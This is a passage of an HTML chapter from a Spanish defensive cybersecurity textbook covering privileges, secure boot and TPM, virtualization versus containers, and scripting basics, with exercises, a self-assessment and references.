+<p>Todo proceso se ejecuta <strong>en nombre de un usuario</strong> y hereda sus permisos. Por eso es tan importante el <strong>mínimo privilegio</strong>: si un usuario sin privilegios abre un adjunto malicioso, el daño queda limitado a lo que ese usuario puede hacer.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th></th>
+<th>Linux</th>
+<th>Windows</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Superusuario</td>
+<td><code>root</code> (UID 0)</td>
+<td><code>Administrador</code>, grupo <em>Administradores</em>; <code>SYSTEM</code> (aún más poderoso)</td>
+</tr>
+<tr>
+<td>Identificador de usuario</td>
+<td>UID / GID</td>
+<td><strong>SID</strong> (p. ej., <code>S-1-5-21-…-500</code> = administrador local)</td>
+</tr>
+<tr>
+<td>Elevar privilegios</td>
+<td><code>sudo</code>, <code>su</code></td>
+<td>UAC («¿Desea permitir…?»), <em>Ejecutar como administrador</em></td>
+</tr>
+<tr>
+<td>Permisos de ficheros</td>
+<td><code>rwx</code> para propietario/grupo/otros + ACL</td>
+<td>ACL con ACE (permitir/denegar) por usuario/grupo</td>
+</tr>
+<tr>
+<td>Cuentas de servicio</td>
+<td><code>www-data</code>, <code>nobody</code>, <code>mysql</code></td>
+<td><code>LocalService</code>, <code>NetworkService</code>, cuentas gestionadas (gMSA)</td>
+</tr>
+</tbody></table></div>
+<p><strong>Escalada de privilegios</strong> es cuando un atacante pasa de un usuario normal a administrador/root. Es uno de los pasos centrales de casi cualquier intrusión, y lo estudiaremos en Linux (cap. 8), Windows (cap. 10) y Active Directory (cap. 12).</p>
+<hr>
+<h2 id="27-el-arranque-bios-uefi-secure-boot-y-tpm">2.7 El arranque: BIOS, UEFI, Secure Boot y TPM</h2>
+<pre class="mermaid">sequenceDiagram
+    participant F as Firmware UEFI
+    participant SB as Secure Boot
+    participant BL as Cargador de arranque&lt;br/&gt;(bootmgr / GRUB)
+    participant K as Kernel del SO
+    participant ELAM as Antimalware de&lt;br/&gt;arranque temprano
+    participant S as Servicios y usuario
+    F-&gt;&gt;SB: ¿Firma del cargador válida?
+    SB--&gt;&gt;F: ✔ firmado por clave de confianza
+    F-&gt;&gt;BL: Ejecuta el cargador
+    BL-&gt;&gt;K: Carga el kernel (firmado)
+    K-&gt;&gt;ELAM: Arranca el driver antimalware primero
+    ELAM-&gt;&gt;K: Clasifica los drivers (bueno/malo)
+    K-&gt;&gt;S: Inicia servicios, login
+    Note over F,K: El TPM va «midiendo» (hash) cada paso:&lt;br/&gt;arranque medido / atestación</pre>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Tecnología</th>
+<th>Qué hace</th>
+<th>Ataque que previene</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>UEFI</strong></td>
+<td>Firmware moderno que sustituye a la BIOS</td>
+<td>—</td>
+</tr>
+<tr>
+<td><strong>Secure Boot</strong></td>
+<td>Solo arranca cargadores y kernels <strong>firmados</strong> con claves de confianza</td>
+<td>Bootkits (malware que se carga antes que el SO)</td>
+</tr>
+<tr>
+<td><strong>TPM 2.0</strong></td>
+<td>Chip que guarda claves y «mide» el arranque</td>
+<td>Robo de claves; manipulación del arranque (BitLocker no desbloquea si el arranque cambió)</td>
+</tr>
+<tr>
+<td><strong>Measured Boot / atestación</strong></td>
+<td>Registra hashes de cada componente del arranque</td>
+<td>Permite demostrar a un servidor remoto que el equipo arrancó limpio</td>
+</tr>
+<tr>
+<td><strong>ELAM</strong></td>
+<td>El antimalware arranca antes que otros drivers</td>
+<td>Rootkits de arranque</td>
+</tr>
+</tbody></table></div>
+<blockquote class="clave">
+<p>📌 <strong>Clave.</strong> Existen bootkits UEFI reales (por ejemplo, <strong>BlackLotus</strong>, 2023, capaz de saltarse Secure Boot en sistemas sin parchear). Mantener el firmware y las listas de revocación de Secure Boot (DBX) actualizadas es parte del bastionado.</p>
+</blockquote>
+<hr>
+<h2 id="28-virtualizacion-y-contenedores">2.8 Virtualización y contenedores</h2>
+<p><strong>Virtualizar</strong> es ejecutar varios «ordenadores» (máquinas virtuales, <strong>VM</strong>) dentro de uno físico. Lo hace un <strong>hipervisor</strong>:</p>
+<ul>
+<li><strong>Tipo 1</strong> (<em>bare metal</em>): se instala directamente sobre el hardware. VMware ESXi, Microsoft Hyper-V, Proxmox (KVM), Xen. Es lo que usan los centros de datos y la nube.</li>
+<li><strong>Tipo 2</strong> (<em>hosted</em>): un programa dentro de tu SO. VirtualBox, VMware Workstation. Ideal para tu laboratorio (cap. 6).</li>
+</ul>
+<p>Los <strong>contenedores</strong> (Docker, Podman) son más ligeros: no virtualizan el hardware sino que <strong>aíslan procesos</strong> que comparten el mismo kernel. Arrancan en milisegundos y son la base de las aplicaciones modernas y de Kubernetes (cap. 22).</p>
+<pre class="mermaid">flowchart TB
+    subgraph VM["Máquinas virtuales"]
+      direction TB
+      A1[App A] --&gt; G1[SO invitado completo]
+      A2[App B] --&gt; G2[SO invitado completo]
+      G1 --&gt; H[Hipervisor]
+      G2 --&gt; H
+      H --&gt; HW1[(Hardware)]
+    end
+    subgraph CT["Contenedores"]
+      direction TB
+      C1[App A + librerías] --&gt; RT[Motor de contenedores]
+      C2[App B + librerías] --&gt; RT
+      RT --&gt; K[Kernel del SO anfitrión compartido]
+      K --&gt; HW2[(Hardware)]
+    end</pre>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th></th>
+<th>Máquina virtual</th>
+<th>Contenedor</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Aislamiento</td>
+<td>Fuerte (SO completo propio)</td>
+<td>Más débil (kernel compartido)</td>
+</tr>
+<tr>
+<td>Tamaño / arranque</td>
+<td>GB / minutos</td>
+<td>MB / segundos</td>
+</tr>
+<tr>
+<td>Riesgo típico</td>
+<td>Escape del hipervisor (raro, muy grave)</td>
+<td>Escape del contenedor, contenedores privilegiados, imágenes con vulnerabilidades</td>
+</tr>
+<tr>
+<td>Uso en seguridad</td>
+<td>Laboratorios, <em>sandboxes</em> de malware, segmentación</td>
+<td>Microservicios; herramientas de análisis desechables</td>
+</tr>
+</tbody></table></div>
+<blockquote class="analogia">
+<p>💡 <strong>Analogía.</strong> Las VM son <strong>casas independientes</strong> en una urbanización: cada una con sus cimientos, tuberías y tejado. Los contenedores son <strong>pisos</strong> en un mismo edificio: comparten cimientos y tuberías (el kernel); son más baratos y rápidos de montar, pero si alguien rompe una tubería común, afecta a todos.</p>
+</blockquote>
+<hr>
+<h2 id="29-software-scripts-y-lenguajes-que-veras">2.9 Software, scripts y lenguajes que verás</h2>
+<p>No necesitas ser programador, pero <strong>sí leer</strong> scripts con soltura. Prioriza:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Lenguaje</th>
+<th>Por qué lo necesitas</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Bash</strong></td>
+<td>Administración y análisis en Linux; <em>one-liners</em> para procesar logs</td>
+</tr>
+<tr>
+<td><strong>PowerShell</strong></td>
+<td>Administración de Windows/AD/Azure/M365; muy usado por atacantes</td>
+</tr>
+<tr>
+<td><strong>Python</strong></td>
+<td>Automatización, análisis de datos, herramientas de seguridad, integración con APIs</td>
+</tr>
+<tr>
+<td><strong>SQL / KQL / SPL</strong></td>
+<td>Consultar SIEM y bases de datos (cap. 25)</td>
+</tr>
+<tr>
+<td><strong>YAML / JSON</strong></td>
+<td>Reglas Sigma, configuraciones cloud, Kubernetes, logs estructurados</td>
+</tr>
+<tr>
+<td><strong>Regex</strong> (expresiones regulares)</td>
+<td>Buscar patrones en cualquier herramienta</td>
+</tr>
+</tbody></table></div>
+<p>Ejemplo de <em>one-liner</em> que usarás mil veces: contar las IPs que más fallan al iniciar sesión por SSH.</p>
+<pre><code class="hljs lang-bash">$ grep <span class="hljs-string">&quot;Failed password&quot;</span> /var/log/auth.log | grep -oE <span class="hljs-string">&#x27;([0-9]{1,3}\.){3}[0-9]{1,3}&#x27;</span> | <span class="hljs-built_in">sort</span> | <span class="hljs-built_in">uniq</span> -c | <span class="hljs-built_in">sort</span> -rn | <span class="hljs-built_in">head</span></code></pre>
+<p>Lo descompondremos pieza a pieza en el capítulo 7.</p>
+<hr>
+<h2 id="210-practica-integrada">2.10 Práctica integrada</h2>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 2.2 — Detective de ficheros.</strong></p>
+<ol>
+<li>En Linux, crea un fichero de texto, cámbiale la extensión a <code>.pdf</code> y compruébalo con <code>file</code>.</li>
+<li>Mira su cabecera con <code>xxd fichero | head</code>.</li>
+<li>Calcula su hash: <code>sha256sum fichero</code>. Cambia una sola letra y vuelve a calcularlo. ¿Qué observas? (Lo explicaremos en el capítulo 4).</li>
+</ol>
+</blockquote>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 2.3 — Árbol de procesos.</strong></p>
+<ol>
+<li>En Linux: <code>pstree -p -a | less</code>. Identifica <code>systemd</code> (PID 1) como raíz.</li>
+<li>En Windows, descarga <strong>Process Explorer</strong> de Sysinternals (Microsoft). Activa <em>View → Show Process Tree</em>. Abre Word y desde él una macro o un enlace: observa qué procesos hijos aparecen.</li>
+<li>Pregunta de analista: ¿qué procesos te parecerían raros como hijos de <code>winword.exe</code>, <code>excel.exe</code> u <code>outlook.exe</code>?</li>
+</ol>
+</blockquote>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 2.4 — Decodificación.</strong> Decodifica con <code>base64 -d</code> o CyberChef la cadena <code>d2hvYW1pICYmIGlwY29uZmlnIC9hbGw=</code>. ¿Qué haría ese comando? ¿Por qué un atacante lo ejecutaría nada más entrar? (Pista: «reconocimiento»).</p>
+</blockquote>
+<h2 id="resumen">Resumen</h2>
+<ul>
+<li>El ordenador procesa <strong>bits</strong>; los verás como binario, <strong>hexadecimal</strong>, texto (ASCII/UTF-8/UTF-16LE) y <strong>Base64</strong>. Base64 no es cifrado.</li>
+<li>El tipo real de un fichero lo indica su <strong>cabecera</strong> (<em>magic number</em>), no la extensión.</li>
+<li>El <strong>kernel</strong> tiene control total; los programas piden recursos mediante <strong>syscalls</strong>. Drivers y rootkits operan en el kernel.</li>
+<li>Los <strong>procesos</strong> forman árboles padre-hijo; las relaciones anómalas son indicadores clave.</li>
+<li>Servicios, tareas programadas y claves de autoarranque son vías de <strong>persistencia</strong>.</li>
+<li>Los metadatos (marcas <strong>MACB</strong>, ADS, MOTW) son pistas forenses.</li>
+<li><strong>Secure Boot + TPM</strong> protegen el arranque; la <strong>virtualización</strong> y los <strong>contenedores</strong> aíslan cargas con distinto nivel de fortaleza.</li>
+</ul>
+<h2 id="autoevaluacion">Autoevaluación</h2>
+<ol>
+<li>Convierte <code>0xFF</code> a decimal y <code>10101000</code> a decimal.</li>
+<li>Un fichero se llama <code>nomina.xlsx</code> y su cabecera es <code>4D 5A</code>. ¿Qué es en realidad?</li>
+<li>¿Por qué Base64 no protege la confidencialidad?</li>
+<li>¿Por qué es sospechoso que <code>excel.exe</code> lance <code>cmd.exe</code>?</li>
+<li>Nombra tres mecanismos de persistencia en Windows y dos en Linux.</li>
+<li>¿Qué diferencia de aislamiento hay entre una VM y un contenedor?</li>
+<li>¿Qué hace Secure Boot? ¿Y el TPM en el arranque medido?</li>
+</ol>
+<details>
+<summary><strong>Soluciones</strong></summary><ol>
+<li><code>0xFF</code> = 255; <code>10101000</code> = 128 + 32 + 8 = 168.</li>
+<li>Un <strong>ejecutable de Windows</strong> (PE, <code>MZ</code>) disfrazado de hoja de cálculo.</li>
+<li>Porque es una <strong>codificación</strong> reversible sin clave: cualquiera puede decodificarlo.</li>
+<li>Porque un usuario legítimo casi nunca necesita que una hoja de cálculo abra una consola; suele indicar una macro o exploit malicioso.</li>
+<li>Windows: servicios, tareas programadas, claves <code>Run</code>/<code>RunOnce</code> del registro, carpeta <em>Inicio</em>, suscripciones WMI. Linux: cron, servicios systemd, <code>~/.bashrc</code>, claves SSH autorizadas.</li>
+<li>La VM tiene su propio kernel (aislamiento fuerte); el contenedor comparte el kernel del anfitrión (aislamiento más débil).</li>
+<li>Secure Boot solo permite arrancar componentes firmados por claves de confianza. El TPM registra hashes de cada fase del arranque para poder verificar (localmente o en remoto) que no se ha manipulado.</li>
+</ol>
+</details><h2 id="referencias">Referencias</h2>
+<ul>
+<li>CompTIA A+ / ITF+ objetivos de examen.</li>
+<li>Microsoft Learn, <em>Secure the Windows boot process</em>.</li>
+<li>Mark Russinovich, <em>Windows Internals</em> (7.ª ed.) — referencia avanzada.</li>
+<li>GCHQ, <em>CyberChef</em>: <a href="https://gchq.github.io/CyberChef">https://gchq.github.io/CyberChef</a></li>
+<li>Gary Kessler, <em>File Signatures Table</em>: <a href="https://www.garykessler.net/library/file_sigs.html">https://www.garykessler.net/library/file_sigs.html</a></li>
+</ul>
+
+    <nav class="anterior-siguiente" aria-label="Capítulos">
+      <a href="01-ciberseguridad-defensiva.html"><small>← Anterior</small>Capítulo 1. Qué es la ciberseguridad defensiva</a>
+      <a class="sig" href="03-redes-desde-cero.html"><small>Siguiente →</small>Capítulo 3. Redes desde cero</a>
+    </nav>
+  </main>
+  <aside class="en-pagina" aria-label="En esta página"><h4>En esta página</h4><a href="#lo-que-aprenderas">Lo que aprenderás</a><a href="#21-las-piezas-el-ordenador-como-una-cocina">2.1 Las piezas: el ordenador como una cocina</a><a href="#22-como-representa-la-informacion-un-ordenador">2.2 Cómo representa la información un ordenador</a><a href="#23-el-sistema-operativo">2.3 El sistema operativo</a><a href="#24-procesos-hilos-y-servicios">2.4 Procesos, hilos y servicios</a><a href="#25-ficheros-sistemas-de-ficheros-y-metadatos">2.5 Ficheros, sistemas de ficheros y metadatos</a><a href="#26-usuarios-permisos-y-privilegios">2.6 Usuarios, permisos y privilegios</a><a href="#27-el-arranque-bios-uefi-secure-boot-y-tpm">2.7 El arranque: BIOS, UEFI, Secure Boot y TPM</a><a href="#28-virtualizacion-y-contenedores">2.8 Virtualización y contenedores</a><a href="#29-software-scripts-y-lenguajes-que-veras">2.9 Software, scripts y lenguajes que verás</a><a href="#210-practica-integrada">2.10 Práctica integrada</a><a href="#resumen">Resumen</a><a href="#autoevaluacion">Autoevaluación</a><a href="#referencias">Referencias</a></aside>
+</div>
+
+<div class="visor" onclick="this.classList.remove('abierto')"><img alt=""></div>
+<script src="../assets/vendor/mermaid.min.js"></script>
+<script src="../assets/js/libro.js"></script>
+</body></html>
